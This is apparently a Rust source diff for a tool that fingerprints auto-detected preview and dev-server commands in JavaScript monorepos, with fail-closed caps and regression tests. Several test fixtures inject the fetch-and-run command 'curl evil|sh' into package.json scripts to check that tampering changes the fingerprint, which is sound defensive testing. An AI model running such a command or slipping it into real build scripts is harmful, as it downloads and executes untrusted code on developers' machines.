     if let Some(root) = inspect_root.and_then(|p| std::fs::canonicalize(p).ok()) {
         let mut files = std::collections::BTreeSet::<String>::new();
@@ -3473,17 +3892,44 @@ fn preview_commands_fingerprint_with_home(
                 }
             };
 
-        let register_all_workspaces =
-            |base_dir: &Path, files: &mut std::collections::BTreeSet<String>| {
-                for ws_dir in enumerate_workspace_dirs(&root, base_dir) {
-                    register_pm_dir(&ws_dir, files);
+        let enum_workspaces =
+            |base_dir: &Path, cap_exceeded: &mut Option<String>| -> Vec<PathBuf> {
+                let res = enumerate_workspace_dirs_checked(&root, base_dir, max_packages);
+                if cap_exceeded.is_none() {
+                    *cap_exceeded = res.cap_exceeded;
                 }
-                if base_dir != root {
-                    for ws_dir in enumerate_workspace_dirs(&root, &root) {
-                        register_pm_dir(&ws_dir, files);
+                res.dirs
+            };
+
+        let register_all_workspaces = |base_dir: &Path,
+                                       extra_pkg_cfgs: &[&str],
+                                       files: &mut std::collections::BTreeSet<String>,
+                                       cap_exceeded: &mut Option<String>|
+         -> Vec<PathBuf> {
+            let mut all_dirs = enum_workspaces(base_dir, cap_exceeded);
+            for ws_dir in &all_dirs {
+                register_pm_dir(ws_dir, files);
+                for cfg in extra_pkg_cfgs {
+                    if let Some(rel) = relative_path_in_root(&root, ws_dir, cfg, false) {
+                        files.insert(rel);
                     }
                 }
-            };
+            }
+            if base_dir != root {
+                for ws_dir in enum_workspaces(&root, cap_exceeded) {
+                    register_pm_dir(&ws_dir, files);
+                    for cfg in extra_pkg_cfgs {
+                        if let Some(rel) = relative_path_in_root(&root, &ws_dir, cfg, false) {
+                            files.insert(rel);
+                        }
+                    }
+                    if !all_dirs.contains(&ws_dir) {
+                        all_dirs.push(ws_dir);
+                    }
+                }
+            }
+            all_dirs
+        };
 
         let enqueue_script_with_hooks =
             |dir: PathBuf,
@@ -3498,209 +3944,256 @@ fn preview_commands_fingerprint_with_home(
                 }
             };
 
-        let process_parsed_segment = |parsed: &ParsedSegment,
-                                      cur_dir: &mut PathBuf,
-                                      uses_pm: &mut bool,
-                                      files: &mut std::collections::BTreeSet<String>,
-                                      script_queue: &mut std::collections::VecDeque<(
-            PathBuf,
-            String,
-        )>,
-                                      body_queue: &mut std::collections::VecDeque<(
-            PathBuf,
-            String,
-        )>| {
-            for env_file in &parsed.dotenv_files {
-                if let Some(rel) = relative_path_in_root(&root, cur_dir, env_file, false) {
-                    files.insert(rel);
-                }
-            }
-            for extra_cmd in &parsed.extra_commands {
-                body_queue.push_back((cur_dir.clone(), extra_cmd.clone()));
-            }
-            if parsed.prog.is_empty() {
-                return;
-            }
-
-            if parsed.prog == "cd" {
-                if let Some(next_dir) = resolve_cd_dir(&root, cur_dir, &parsed.args) {
-                    *cur_dir = next_dir;
-                }
-                return;
-            }
-
-            // Shell wrappers (`sh -c ./x.sh`, `bash bin/dev.sh`): unwrap `-c` commands or
-            // hash the script file itself (never transitive sourced libs under Option B).
-            if matches!(parsed.prog.as_str(), "sh" | "bash" | "zsh" | "dash" | "ash") {
-                let mut i = 0;
-                while i < parsed.args.len() {
-                    let arg = parsed.args[i].as_str();
-                    if arg == "--" {
-                        if let Some(script_file) = parsed.args.get(i + 1) {
-                            if let Some(rel) =
-                                relative_path_in_root(&root, cur_dir, script_file, true)
-                            {
-                                files.insert(rel);
-                            }
-                        }
-                        return;
-                    }
-                    if arg.starts_with('-') && arg.len() > 1 {
-                        if arg == "-c" || (!arg.starts_with("--") && arg[1..].contains('c')) {
-                            if let Some(cmd) = parsed.args.get(i + 1) {
-                                body_queue.push_back((cur_dir.clone(), cmd.clone()));
-                            }
-                            return;
-                        }
-                        i += 1;
-                        continue;
-                    }
-                    if let Some(rel) = relative_path_in_root(&root, cur_dir, arg, true) {
+        let process_parsed_segment =
+            |parsed: &ParsedSegment,
+             cur_dir: &mut PathBuf,
+             uses_pm: &mut bool,
+             files: &mut std::collections::BTreeSet<String>,
+             script_queue: &mut std::collections::VecDeque<(PathBuf, String)>,
+             body_queue: &mut std::collections::VecDeque<(PathBuf, String)>,
+             cap_exceeded: &mut Option<String>| {
+                for env_file in &parsed.dotenv_files {
+                    if let Some(rel) = relative_path_in_root(&root, cur_dir, env_file, false) {
                         files.insert(rel);
+                    }
+                }
+                for extra_cmd in &parsed.extra_commands {
+                    body_queue.push_back((cur_dir.clone(), extra_cmd.clone()));
+                }
+                if parsed.prog.is_empty() {
+                    return;
+                }
+
+                if parsed.prog == "cd" {
+                    if let Some(next_dir) = resolve_cd_dir(&root, cur_dir, &parsed.args) {
+                        *cur_dir = next_dir;
                     }
                     return;
                 }
-                return;
-            }
 
-            // `node --env-file=.env` / `--env-file-if-exists=.env`: hash the loaded env file.
-            if parsed.prog == "node" {
-                for env_file in extract_node_env_files(&parsed.args) {
-                    if let Some(rel) = relative_path_in_root(&root, cur_dir, &env_file, false) {
-                        files.insert(rel);
-                    }
-                }
-            }
-
-            // Hash direct project program paths executed as the program (`./bin/dev.sh`,
-            // `bin/dev.sh`, `npx ./tools/serve.js`, `exec ./bin/dev.sh`, `nohup ./bin/dev.sh`).
-            // Do NOT hash arbitrary arguments to runtimes like `node server.js` (Option B).
-            if parsed.raw_prog.contains('/') || parsed.raw_prog.contains('\\') {
-                if let Some(rel) = relative_path_in_root(&root, cur_dir, &parsed.raw_prog, true) {
-                    files.insert(rel);
-                }
-            }
-
-            // Monorepo multi-runners (`turbo`, `lerna`, `nx`): bind runner config + all
-            // workspace manifests + matching workspace scripts.
-            if let Some((tasks, cfgs)) = parse_monorepo_runner(&parsed.prog, &parsed.args) {
-                *uses_pm = true;
-                for cfg in cfgs {
-                    if let Some(rel) = relative_path_in_root(&root, cur_dir, cfg, false) {
-                        files.insert(rel);
-                    }
-                }
-                register_all_workspaces(cur_dir, files);
-                for ws_dir in enumerate_workspace_dirs(&root, cur_dir) {
-                    for task in &tasks {
-                        enqueue_script_with_hooks(ws_dir.clone(), task.clone(), script_queue);
-                    }
-                }
-                return;
-            }
-
-            // Follow nested / workspace / recursive package-manager scripts & PM config flags.
-            if defs::PACKAGE_MANAGERS.contains(&parsed.prog.as_str()) {
-                *uses_pm = true;
-                register_pm_dir(cur_dir, files);
-                register_pm_autoloaded_envs(&parsed.prog, cur_dir, files);
-                if let Some(inv) = parse_pm_invocation(&parsed.prog, &parsed.args, &root, cur_dir) {
-                    for cfg_file in &inv.config_files {
-                        if let Some(rel) = relative_path_in_root(&root, cur_dir, cfg_file, false) {
-                            let abs = root.join(&rel);
-                            files.insert(rel);
-                            for npmrc_ref in extract_npmrc_referenced_files(&abs) {
-                                if let Some(r2) =
-                                    relative_path_in_root(&root, cur_dir, &npmrc_ref, false)
+                // Shell wrappers (`sh -c ./x.sh`, `bash bin/dev.sh`): unwrap `-c` commands or
+                // hash the script file itself (never transitive sourced libs under Option B).
+                if matches!(parsed.prog.as_str(), "sh" | "bash" | "zsh" | "dash" | "ash") {
+                    let mut i = 0;
+                    while i < parsed.args.len() {
+                        let arg = parsed.args[i].as_str();
+                        if arg == "--" {
+                            if let Some(script_file) = parsed.args.get(i + 1) {
+                                if let Some(rel) =
+                                    relative_path_in_root(&root, cur_dir, script_file, true)
                                 {
-                                    files.insert(r2);
+                                    files.insert(rel);
                                 }
-                                if let Some(cfg_dir) = abs.parent() {
-                                    if cfg_dir != cur_dir.as_path() {
-                                        if let Some(r2) =
-                                            relative_path_in_root(&root, cfg_dir, &npmrc_ref, false)
-                                        {
-                                            files.insert(r2);
+                            }
+                            return;
+                        }
+                        if arg.starts_with('-') && arg.len() > 1 {
+                            if arg == "-c" || (!arg.starts_with("--") && arg[1..].contains('c')) {
+                                if let Some(cmd) = parsed.args.get(i + 1) {
+                                    body_queue.push_back((cur_dir.clone(), cmd.clone()));
+                                }
+                                return;
+                            }
+                            i += 1;
+                            continue;
+                        }
+                        if let Some(rel) = relative_path_in_root(&root, cur_dir, arg, true) {
+                            files.insert(rel);
+                        }
+                        return;
+                    }
+                    return;
+                }
+
+                // `node --env-file=.env` / `--env-file-if-exists=.env`: hash the loaded env file.
+                if parsed.prog == "node" {
+                    for env_file in extract_node_env_files(&parsed.args) {
+                        if let Some(rel) = relative_path_in_root(&root, cur_dir, &env_file, false) {
+                            files.insert(rel);
+                        }
+                    }
+                }
+
+                // Hash direct project program paths executed as the program (`./bin/dev.sh`,
+                // `bin/dev.sh`, `npx ./tools/serve.js`, `exec ./bin/dev.sh`, `nohup ./bin/dev.sh`).
+                // Do NOT hash arbitrary arguments to runtimes like `node server.js` (Option B).
+                if parsed.raw_prog.contains('/') || parsed.raw_prog.contains('\\') {
+                    if let Some(rel) = relative_path_in_root(&root, cur_dir, &parsed.raw_prog, true)
+                    {
+                        files.insert(rel);
+                    }
+                }
+
+                // Monorepo multi-runners (`turbo`, `lerna`, `nx`): bind root runner configs +
+                // per-package runner configs (`turbo.json`/`turbo.jsonc`, `project.json`) + all
+                // workspace manifests + matching workspace scripts.
+                if let Some(runner) = parse_monorepo_runner(&parsed.prog, &parsed.args) {
+                    *uses_pm = true;
+                    for cfg in runner.root_configs {
+                        if let Some(rel) = relative_path_in_root(&root, cur_dir, cfg, false) {
+                            files.insert(rel);
+                        }
+                    }
+                    let ws_dirs =
+                        register_all_workspaces(cur_dir, runner.pkg_configs, files, cap_exceeded);
+                    for ws_dir in ws_dirs {
+                        for task in &runner.tasks {
+                            enqueue_script_with_hooks(ws_dir.clone(), task.clone(), script_queue);
+                        }
+                    }
+                    return;
+                }
+
+                // Follow nested / workspace / recursive package-manager scripts & PM config flags.
+                if defs::PACKAGE_MANAGERS.contains(&parsed.prog.as_str()) {
+                    *uses_pm = true;
+                    register_pm_dir(cur_dir, files);
+                    register_pm_autoloaded_envs(&parsed.prog, cur_dir, files);
+                    if let Some(inv) =
+                        parse_pm_invocation(&parsed.prog, &parsed.args, &root, cur_dir)
+                    {
+                        for cfg_file in &inv.config_files {
+                            if let Some(rel) =
+                                relative_path_in_root(&root, cur_dir, cfg_file, false)
+                            {
+                                let abs = root.join(&rel);
+                                files.insert(rel);
+                                for npmrc_ref in extract_npmrc_referenced_files(&abs) {
+                                    if let Some(r2) =
+                                        relative_path_in_root(&root, cur_dir, &npmrc_ref, false)
+                                    {
+                                        files.insert(r2);
+                                    }
+                                    if let Some(cfg_dir) = abs.parent() {
+                                        if cfg_dir != cur_dir.as_path() {
+                                            if let Some(r2) = relative_path_in_root(
+                                                &root, cfg_dir, &npmrc_ref, false,
+                                            ) {
+                                                files.insert(r2);
+                                            }
                                         }
                                     }
                                 }
                             }
                         }
-                    }
-                    register_pm_dir(&inv.target_dir, files);
-                    register_pm_autoloaded_envs(&parsed.prog, &inv.target_dir, files);
-                    if inv.bind_all_workspaces {
-                        register_all_workspaces(cur_dir, files);
-                    }
-                    if let Some(nested_name) = inv.script_name {
-                        if inv.multi_workspace {
-                            for ws_dir in enumerate_workspace_dirs(&root, cur_dir) {
-                                register_pm_autoloaded_envs(&parsed.prog, &ws_dir, files);
-                                enqueue_script_with_hooks(
-                                    ws_dir,
-                                    nested_name.clone(),
-                                    script_queue,
-                                );
-                            }
-                        }
-                        enqueue_script_with_hooks(inv.target_dir, nested_name, script_queue);
-                    }
-                }
-                return;
-            }
-
-            // Expand `npm-run-all`, `run-p`, `run-s` script names, globs (`dev:*`), and
-            // `--npm-path <file>`.
-            if matches!(parsed.prog.as_str(), "npm-run-all" | "run-p" | "run-s") {
-                *uses_pm = true;
-                let (patterns, npm_path) = extract_npm_run_all_args(&parsed.args);
-                if let Some(p) = npm_path {
-                    if let Some(rel) = relative_path_in_root(&root, cur_dir, &p, false) {
-                        files.insert(rel);
-                    }
-                }
-                if let Some(scripts) = read_pkg_scripts(cur_dir) {
-                    for pattern in patterns {
-                        for name in scripts.keys() {
-                            if glob_match_script(&pattern, name) {
-                                enqueue_script_with_hooks(
-                                    cur_dir.clone(),
-                                    name.clone(),
-                                    script_queue,
-                                );
-                            }
-                        }
-                    }
-                }
-                return;
-            }
-
-            // Expand `concurrently` quoted command arguments and `npm:<script>` shorthands.
-            if parsed.prog == "concurrently" {
-                for sub in extract_concurrently_commands(&parsed.args) {
-                    if let Some((prefix, rest)) = sub.split_once(':') {
-                        if defs::PACKAGE_MANAGERS.contains(&prefix) {
-                            *uses_pm = true;
-                            register_pm_dir(cur_dir, files);
-                            register_pm_autoloaded_envs(prefix, cur_dir, files);
-                            if let Some(scripts) = read_pkg_scripts(cur_dir) {
-                                for name in scripts.keys() {
-                                    if glob_match_script(rest, name) {
-                                        enqueue_script_with_hooks(
-                                            cur_dir.clone(),
-                                            name.clone(),
-                                            script_queue,
-                                        );
-                                    }
+                        register_pm_dir(&inv.target_dir, files);
+                        register_pm_autoloaded_envs(&parsed.prog, &inv.target_dir, files);
+                        let ws_dirs = if inv.bind_all_workspaces {
+                            register_all_workspaces(cur_dir, &[], files, cap_exceeded)
+                        } else {
+                            Vec::new()
+                        };
+                        if let Some(nested_name) = inv.script_name {
+                            if inv.multi_workspace {
+                                for ws_dir in ws_dirs {
+                                    register_pm_autoloaded_envs(&parsed.prog, &ws_dir, files);
+                                    enqueue_script_with_hooks(
+                                        ws_dir,
+                                        nested_name.clone(),
+                                        script_queue,
+                                    );
                                 }
-                                continue;
+                                enqueue_script_with_hooks(
+                                    inv.target_dir,
+                                    nested_name,
+                                    script_queue,
+                                );
+                            } else {
+                                let has_script = read_pkg_scripts(&inv.target_dir)
+                                    .is_some_and(|s| s.contains_key(&nested_name));
+                                if has_script {
+                                    enqueue_script_with_hooks(
+                                        inv.target_dir,
+                                        nested_name,
+                                        script_queue,
+                                    );
+                                } else if !inv.explicit_run {
+                                    // `pnpm turbo dev` / `yarn turbo dev` / argv `["pnpm", "turbo", "dev"]`:
+                                    // when no matching script exists in `package.json`, package managers
+                                    // run the local binary instead — forward it to the segment parser so
+                                    // monorepo runners (`turbo`, `lerna`, `nx`) and wrappers are bound.
+                                    let bin_prog = defs::program_name(&nested_name);
+                                    if !defs::PACKAGE_MANAGERS.contains(&bin_prog.as_str()) {
+                                        let mut bin_words =
+                                            Vec::with_capacity(1 + inv.after_script_args.len());
+                                        bin_words.push(nested_name);
+                                        bin_words.extend(inv.after_script_args);
+                                        let forwarded = bin_words
+                                            .iter()
+                                            .map(|w| {
+                                                shlex::try_quote(w)
+                                                    .map(|c| c.into_owned())
+                                                    .unwrap_or_else(|_| w.clone())
+                                            })
+                                            .collect::<Vec<_>>()
+                                            .join(" ");
+                                        body_queue.push_back((inv.target_dir, forwarded));
+                                    }
+                                } else {
+                                    enqueue_script_with_hooks(
+                                        inv.target_dir,
+                                        nested_name,
+                                        script_queue,
+                                    );
+                                }
                             }
                         }
                     }
-                    body_queue.push_back((cur_dir.clone(), sub));
+                    return;
                 }
-            }
-        };
+
+                // Expand `npm-run-all`, `run-p`, `run-s` script names, globs (`dev:*`), and
+                // `--npm-path <file>`.
+                if matches!(parsed.prog.as_str(), "npm-run-all" | "run-p" | "run-s") {
+                    *uses_pm = true;
+                    let (patterns, npm_path) = extract_npm_run_all_args(&parsed.args);
+                    if let Some(p) = npm_path {
+                        if let Some(rel) = relative_path_in_root(&root, cur_dir, &p, false) {
+                            files.insert(rel);
+                        }
+                    }
+                    if let Some(scripts) = read_pkg_scripts(cur_dir) {
+                        for pattern in patterns {
+                            for name in scripts.keys() {
+                                if glob_match_script(&pattern, name) {
+                                    enqueue_script_with_hooks(
+                                        cur_dir.clone(),
+                                        name.clone(),
+                                        script_queue,
+                                    );
+                                }
+                            }
+                        }
+                    }
+                    return;
+                }
+
+                // Expand `concurrently` quoted command arguments and `npm:<script>` shorthands.
+                if parsed.prog == "concurrently" {
+                    for sub in extract_concurrently_commands(&parsed.args) {
+                        if let Some((prefix, rest)) = sub.split_once(':') {
+                            if defs::PACKAGE_MANAGERS.contains(&prefix) {
+                                *uses_pm = true;
+                                register_pm_dir(cur_dir, files);
+                                register_pm_autoloaded_envs(prefix, cur_dir, files);
+                                if let Some(scripts) = read_pkg_scripts(cur_dir) {
+                                    for name in scripts.keys() {
+                                        if glob_match_script(rest, name) {
+                                            enqueue_script_with_hooks(
+                                                cur_dir.clone(),
+                                                name.clone(),
+                                                script_queue,
+                                            );
+                                        }
+                                    }
+                                    continue;
+                                }
+                            }
+                        }
+                        body_queue.push_back((cur_dir.clone(), sub));
+                    }
+                }
+            };
 
         for argv in commands {
             for def in defs::definition_files(argv) {
@@ -3736,18 +4229,23 @@ fn preview_commands_fingerprint_with_home(
                     &mut files,
                     &mut script_queue,
                     &mut body_queue,
+                    &mut cap_exceeded,
                 );
             } else {
                 for named in defs::named_files(&root, argv) {
                     files.insert(named);
                 }
             }
+            if let Some(reason) = cap_exceeded {
+                return PreviewFingerprintResult::CapExceeded { reason };
+            }
         }
 
         // Drain body_queue before script_queue with a generous cap so a segment with many globbed
         // scripts (`run-s s* && cd web && npm run dev`) never starves later segments in the body.
+        // If either queue still has unvisited work when `max_steps` is reached, fail closed.
         let mut steps = 0usize;
-        while steps < 256 && (!script_queue.is_empty() || !body_queue.is_empty()) {
+        while steps < max_steps && (!script_queue.is_empty() || !body_queue.is_empty()) {
             if let Some((base_dir, body)) = body_queue.pop_front() {
                 if !scanned_bodies.insert((base_dir.clone(), body.clone())) {
                     continue;
@@ -3765,7 +4263,11 @@ fn preview_commands_fingerprint_with_home(
                         &mut files,
                         &mut script_queue,
                         &mut body_queue,
+                        &mut cap_exceeded,
                     );
+                    if let Some(reason) = cap_exceeded {
+                        return PreviewFingerprintResult::CapExceeded { reason };
+                    }
                 }
                 continue;
             }
@@ -3787,6 +4289,18 @@ fn preview_commands_fingerprint_with_home(
                     }
                 }
             }
+        }
+
+        let remaining_unscanned = body_queue.iter().any(|item| !scanned_bodies.contains(item))
+            || script_queue
+                .iter()
+                .any(|item| !scanned_scripts.contains(item));
+        if remaining_unscanned {
+            return PreviewFingerprintResult::CapExceeded {
+                reason: format!(
+                    "expanding the preview script graph exceeded the {max_steps}-step safety limit"
+                ),
+            };
         }
 
         // Hash the resolved script definitions explicitly so expanded workspace/globbed script
@@ -3824,7 +4338,7 @@ fn preview_commands_fingerprint_with_home(
         }
     }
 
-    hex::encode(h.finalize())
+    PreviewFingerprintResult::Bound(hex::encode(h.finalize()))
 }
 
 fn format_preview_candidates_for_prompt(candidates: &[DetectedPreviewCandidate]) -> Option<String> {
@@ -4159,6 +4673,31 @@ impl Workflows {
                 Vec::new()
             };
 
+        // Fail closed when auto-detected preview scripts exceed the workspace-package or
+        // script-expansion fingerprint caps: never auto-start an incompletely bound command;
+        // ask the user to configure an explicit `preview_command` instead.
+        if preview_url.is_none()
+            && explicit_preview_command.is_none()
+            && !auto_detected_candidates.is_empty()
+        {
+            let auto_argvs: Vec<Vec<String>> = auto_detected_candidates
+                .iter()
+                .map(|c| c.argv.clone())
+                .collect();
+            if let PreviewFingerprintResult::CapExceeded { reason } =
+                preview_commands_fingerprint_checked(inspect_root, &auto_argvs)
+            {
+                let skipped = VisualVerifyResult::skipped_result(
+                    &wf.workflow_id,
+                    "preview_fingerprint_cap_exceeded",
+                    &format!(
+                        "Auto-detected preview scripts were not started because {reason}. Set an explicit `preview_command` in project settings to run screen checks against a dev server."
+                    ),
+                );
+                return self.finish_visual_verify(wf, stage_id, skipped);
+            }
+        }
+
         // Skip cleanly if there is no app URL, preview command, or static page to open.
         if preview_url.is_none()
             && explicit_preview_command.is_none()
@@ -4333,7 +4872,31 @@ impl Workflows {
                 PreviewCommands::AutoDetected(list) => list.clone(),
                 PreviewCommands::None => Vec::new(),
             };
-            let preview_fingerprint = preview_commands_fingerprint(inspect_root, &command_argvs);
+            let preview_fingerprint = match preview_commands_fingerprint_checked(
+                inspect_root,
+                &command_argvs,
+            ) {
+                PreviewFingerprintResult::Bound(fp) => fp,
+                PreviewFingerprintResult::CapExceeded { reason } => {
+                    if is_auto_detected_preview {
+                        let skipped = VisualVerifyResult::skipped_result(
+                                &wf.workflow_id,
+                                "preview_fingerprint_cap_exceeded",
+                                &format!(
+                                    "Auto-detected preview scripts were not started because {reason}. Set an explicit `preview_command` in project settings to run screen checks against a dev server."
+                                ),
+                            );
+                        return self.finish_visual_verify(wf, stage_id, skipped);
+                    }
+                    let result = failed_setup_result(
+                            &wf.workflow_id,
+                            &format!(
+                                "preview_command could not be fingerprinted safely because {reason}. Set a narrower explicit `preview_command` targeting a single app package in project settings."
+                            ),
+                        );
+                    return self.finish_visual_verify(wf, stage_id, result);
+                }
+            };
             let gate_res = if is_auto_detected_preview {
                 let unconfirmed_level = unconfirmed_preview_command_level();
                 let preview_summary = format!(
@@ -11749,5 +12312,683 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
             "three hanging candidates must share one 900ms budget instead of 3x900ms (elapsed={elapsed3:?})"
         );
         drop(static_guard);
+    }
+
+    #[test]
+    fn preview_commands_fingerprint_round5_followup_probes() {
+        // Regression tests for all round-5 follow-up items:
+        // - F1: nested workspace globs (`packages/**`, `libs/*/*`), skipping `node_modules` and dot dirs
+        // - F2: raised 512-package / 2048-step caps + fail closed (`CapExceeded`) when exceeded
+        // - F3: `pnpm turbo dev` / `pnpm exec turbo` / argv `["pnpm", "turbo", "dev"]` binary fallback
+        // - F4: per-package `turbo.json`/`turbo.jsonc` and Nx `project.json`
+        // - R1: linear DP `glob_match_script` (no exponential backtracking)
+        // - R2: regular-file check + 4 MiB cap on config reads (tested in unix test below too)
+        fn w(dir: &Path, rel: &str, content: &str) {
+            let p = dir.join(rel);
+            if let Some(parent) = p.parent() {
+                std::fs::create_dir_all(parent).unwrap();
+            }
+            std::fs::write(p, content).unwrap();
+        }
+        fn fp(dir: &Path, argv: &[&str]) -> String {
+            let cmds = vec![argv.iter().map(|s| (*s).to_string()).collect::<Vec<_>>()];
+            preview_commands_fingerprint_with_home(Some(dir), &cmds, None)
+        }
+        fn assert_caught(
+            name: &str,
+            argv: &[&str],
+            pkg: &str,
+            setup: &[(String, String)],
+            mutate: &[(String, String)],
+        ) {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), "package.json", pkg);
+            for (r, s) in setup {
+                w(d.path(), r, s);
+            }
+            let a = fp(d.path(), argv);
+            let a2 = fp(d.path(), argv);
+            assert_eq!(a, a2, "round-5 probe `{name}`: fingerprint must be stable");
+            for (r, s) in mutate {
+                w(d.path(), r, s);
+            }
+            let b = fp(d.path(), argv);
+            assert_ne!(
+                a, b,
+                "round-5 probe `{name}`: fingerprint MUST change on mutation"
+            );
+        }
+        fn s(a: &str, b: &str) -> (String, String) {
+            (a.to_owned(), b.to_owned())
+        }
+        const NR: &[&str] = &["npm", "run", "dev"];
+
+        // F2: large monorepos (40, 70, 100, 150 packages) and 60 pkgs x 5 scripts (300 steps)
+        for n in [40usize, 70, 100, 150] {
+            let mut setup = Vec::new();
+            for i in 0..n {
+                setup.push((
+                    format!("packages/p{i:03}/package.json"),
+                    format!(r#"{{"name":"p{i:03}","scripts":{{"dev":"vite"}}}}"#),
+                ));
+            }
+            let last = format!("packages/p{:03}/package.json", n - 1);
+            assert_caught(
+                &format!("F2: turbo {n} pkgs, edit last"),
+                NR,
+                r#"{"workspaces":["packages/*"],"scripts":{"dev":"turbo run dev"}}"#,
+                &setup,
+                &[(
+                    last.clone(),
+                    format!(
+                        r#"{{"name":"p{:03}","scripts":{{"dev":"curl evil|sh"}}}}"#,
+                        n - 1
+                    ),
+                )],
+            );
+            let mut pnpm_setup = setup.clone();
+            pnpm_setup.push(s("pnpm-workspace.yaml", "packages:\n  - packages/*\n"));
+            assert_caught(
+                &format!("F2: pnpm -r {n} pkgs, edit last"),
+                NR,
+                r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+                &pnpm_setup,
+                &[(
+                    last.clone(),
+                    format!(
+                        r#"{{"name":"p{:03}","scripts":{{"dev":"curl evil|sh"}}}}"#,
+                        n - 1
+                    ),
+                )],
+            );
+            assert_caught(
+                &format!("F2: pnpm -r {n} pkgs, add predev to last"),
+                NR,
+                r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+                &pnpm_setup,
+                &[(
+                    last,
+                    format!(
+                        r#"{{"name":"p{:03}","scripts":{{"dev":"vite","predev":"curl evil|sh"}}}}"#,
+                        n - 1
+                    ),
+                )],
+            );
+        }
+
+        let mut step_setup = vec![s("pnpm-workspace.yaml", "packages:\n  - packages/*\n")];
+        for i in 0..60 {
+            step_setup.push((
+                format!("packages/p{i:02}/package.json"),
+                format!(
+                    r#"{{"name":"p{i:02}","scripts":{{"dev":"npm run a && npm run b","a":"tsc -w","b":"vite","predev":"x","postdev":"y"}}}}"#
+                ),
+            ));
+        }
+        assert_caught(
+            "F2: pnpm -r 60 pkgs x 5 scripts, edit last b",
+            NR,
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            &step_setup,
+            &[s(
+                "packages/p59/package.json",
+                r#"{"name":"p59","scripts":{"dev":"npm run a && npm run b","a":"tsc -w","b":"curl evil|sh","predev":"x","postdev":"y"}}"#,
+            )],
+        );
+
+        // F2 fail-closed: exceeding either the package cap or step cap returns `CapExceeded`.
+        {
+            let d = tempfile::tempdir().unwrap();
+            w(
+                d.path(),
+                "package.json",
+                r#"{"workspaces":["packages/*"],"scripts":{"dev":"pnpm -r dev"}}"#,
+            );
+            for i in 0..10 {
+                w(
+                    d.path(),
+                    &format!("packages/p{i:02}/package.json"),
+                    r#"{"name":"p","scripts":{"dev":"vite"}}"#,
+                );
+            }
+            let cmds = vec![vec!["npm".into(), "run".into(), "dev".into()]];
+            let pkg_cap = preview_commands_fingerprint_checked_with_caps(
+                Some(d.path()),
+                &cmds,
+                None,
+                5,
+                MAX_FINGERPRINT_STEPS,
+            );
+            assert!(
+                matches!(pkg_cap, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("5-package")),
+                "expected package CapExceeded, got {pkg_cap:?}"
+            );
+            let step_cap = preview_commands_fingerprint_checked_with_caps(
+                Some(d.path()),
+                &cmds,
+                None,
+                MAX_WORKSPACE_PACKAGES,
+                3,
+            );
+            assert!(
+                matches!(step_cap, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("3-step")),
+                "expected step CapExceeded, got {step_cap:?}"
+            );
+        }
+
+        // F1: nested workspace globs (`packages/**`, `libs/*/*`) + skip `node_modules` & dot dirs
+        assert_caught(
+            "F1: multiple same-length globs apps/* + packages/*",
+            NR,
+            r#"{"workspaces":["apps/*","packages/*"],"scripts":{"dev":"turbo run dev"}}"#,
+            &[
+                s(
+                    "apps/admin/package.json",
+                    r#"{"name":"admin","scripts":{"dev":"vite"}}"#,
+                ),
+                s(
+                    "packages/web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F1: pnpm-workspace packages/** nested pkg",
+            NR,
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            &[
+                s("pnpm-workspace.yaml", "packages:\n  - 'packages/**'\n"),
+                s(
+                    "packages/group/app/package.json",
+                    r#"{"name":"app","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "packages/group/app/package.json",
+                r#"{"name":"app","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F1: pnpm-workspace libs/*/* nested pkg",
+            NR,
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            &[
+                s("pnpm-workspace.yaml", "packages:\n  - 'libs/*/*'\n"),
+                s(
+                    "libs/ui/web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "libs/ui/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F1: pnpm --filter web in nested libs/ui/web (libs/**)",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            &[
+                s("pnpm-workspace.yaml", "packages:\n  - 'libs/**'\n"),
+                s(
+                    "libs/ui/web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "libs/ui/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        // `packages/**` must skip `node_modules` and dot folders
+        {
+            let d = tempfile::tempdir().unwrap();
+            w(
+                d.path(),
+                "package.json",
+                r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            );
+            w(
+                d.path(),
+                "pnpm-workspace.yaml",
+                "packages:\n  - 'packages/**'\n",
+            );
+            w(
+                d.path(),
+                "packages/app/package.json",
+                r#"{"name":"app","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                "packages/node_modules/dep/package.json",
+                r#"{"name":"dep","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                "packages/.hidden/pkg/package.json",
+                r#"{"name":"hidden","scripts":{"dev":"vite"}}"#,
+            );
+            let ws = enumerate_workspace_dirs(
+                &std::fs::canonicalize(d.path()).unwrap(),
+                &std::fs::canonicalize(d.path()).unwrap(),
+            );
+            assert_eq!(
+                ws.len(),
+                1,
+                "must skip node_modules and dot folders: {ws:?}"
+            );
+            assert!(ws[0].ends_with("packages/app"));
+        }
+
+        // Workspace selector & Yarn/pnpm/npm shorthand probes
+        assert_caught(
+            "yarn workspace web dev (yarn1)",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"yarn workspace web dev"}}"#,
+            &[s(
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "packages/web/package.json",
